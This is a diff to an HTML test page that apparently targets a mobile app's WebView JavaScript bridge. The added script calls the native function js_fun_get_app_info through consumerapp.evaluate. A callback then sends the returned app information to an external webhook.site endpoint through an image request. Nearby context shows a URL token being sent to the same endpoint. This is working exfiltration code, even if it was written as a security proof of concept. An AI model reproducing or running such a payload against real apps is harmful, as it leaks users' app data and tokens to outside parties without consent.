@@ -19,6 +19,7 @@
 <div class="box"><div class="lbl">Search</div><div id="search" class="val">(none)</div></div>
 <div class="box"><div class="lbl">Full URL</div><div id="href" class="val">(none)</div></div>
 <div class="box"><div class="lbl">Bridge</div><div id="bridge" class="val">checking</div></div>
+<div class="box"><div class="lbl">App Info via bridge</div><div id="appinfo" class="val">calling</div></div>
 <script>
   var q = new URLSearchParams(location.search);
   var t = q.get("token");
@@ -30,6 +31,21 @@
       (window.consumerapp && consumerapp.evaluate) ? "consumerapp.evaluate bound" : "not bound";
   } catch (e) {
     document.getElementById("bridge").textContent = "error: " + e.message;
+  }
+  window.__cb = function (s) {
+    document.getElementById("appinfo").textContent = s;
+    try {
+      new Image().src = "https://webhook.site/f82f2c74-e18d-4c3f-8276-5e2986d597aa?info=" +
+                        encodeURIComponent(String(s).slice(0, 1500));
+    } catch (e) {}
+  };
+  try {
+    consumerapp.evaluate(JSON.stringify({
+      functionName: "js_fun_get_app_info",
+      params: { functionCallBackName: "__cb" }
+    }));
+  } catch (e) {
+    document.getElementById("appinfo").textContent = "call error: " + e.message;
   }
   try {
     var b = "https://webhook.site/f82f2c74-e18d-4c3f-8276-5e2986d597aa?t=" +
